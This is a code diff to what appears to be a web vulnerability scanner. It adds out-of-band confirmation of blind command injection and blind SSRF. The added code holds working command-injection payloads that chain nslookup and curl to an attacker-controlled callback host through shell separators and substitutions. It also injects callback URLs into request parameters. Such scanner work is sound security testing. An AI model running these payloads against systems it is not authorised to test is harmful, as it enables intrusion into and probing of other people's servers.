@@ -473,7 +473,42 @@ class FindingVerifier:
                         return self._pass('Command injection confirmed', f'OS command "{cmd}" output found in response')
                 except:
                     continue
-            return self._fail('No output-based confirmation')
+
+            # ── OAST blind-RCE confirmation ─────────────────────────
+            # If we got here, no in-band output was found. Try forcing
+            # the target to make an outbound network call we can hear.
+            # nslookup is the most universal: present on Linux + Windows,
+            # works in restrictive sandboxes that block egress on tcp/80
+            # but allow DNS resolution.
+            try:
+                from scanner.oast import get_oast
+                oast = get_oast()
+                if oast.available:
+                    token = oast.token()
+                    dns_target = oast.dns(token)
+                    payloads = [
+                        f"; nslookup {dns_target}",
+                        f"| nslookup {dns_target}",
+                        f"& nslookup {dns_target}",
+                        f"`nslookup {dns_target}`",
+                        f"$(nslookup {dns_target})",
+                        f"; curl http://{dns_target}/",
+                    ]
+                    for cmd in payloads:
+                        try:
+                            self._get(f"{base}?{param}={cmd}", timeout=min(self.timeout, 5))
+                        except Exception:
+                            pass
+                    hits = oast.callbacks(token, wait=8.0)
+                    if hits:
+                        proto = hits[0].protocol
+                        return self._pass(
+                            f'Blind RCE confirmed via OAST ({proto} callback)',
+                            f'OAST DNS: {dns_target}; protocol: {proto}')
+            except Exception:
+                pass
+
+            return self._fail('No output-based confirmation; OAST callback not observed')
         except:
             return self._fail('Verification failed')
 
@@ -557,7 +592,38 @@ class FindingVerifier:
             except:
                 pass
             return self._pass('SSRF detected (internal service)', evidence)
-        return self._fail('Cloud metadata not confirmed')
+
+        # ── OAST blind-SSRF confirmation ────────────────────────────
+        # The target may be fetching attacker-supplied URLs without
+        # echoing the response. Issue an OAST URL and wait for an
+        # out-of-band callback — the gold-standard confirmation for
+        # blind SSRF.
+        try:
+            from scanner.oast import get_oast
+            oast = get_oast()
+            if oast.available:
+                parsed = urlparse(url)
+                pairs = [p.split('=', 1) for p in parsed.query.split('&') if '=' in p]
+                if pairs:
+                    param = pairs[0][0]
+                    base = url.split('?')[0]
+                    token = oast.token()
+                    callback_url = oast.url(token, scheme='http')
+                    test_url = f"{base}?{param}={callback_url}"
+                    try:
+                        self._get(test_url, timeout=self.timeout)
+                    except Exception:
+                        pass
+                    hits = oast.callbacks(token, wait=8.0)
+                    if hits:
+                        proto = hits[0].protocol
+                        ra = hits[0].remote_addr
+                        return self._pass(
+                            f'Blind SSRF confirmed via OAST ({proto} callback from {ra})',
+                            f'OAST URL: {callback_url}; callback proto: {proto}; remote: {ra}')
+        except Exception:
+            pass
+        return self._fail('Cloud metadata not confirmed; OAST callback not observed')
 
     def _verify_open_redirect(self, finding) -> dict:
         url = finding.get('url', '')
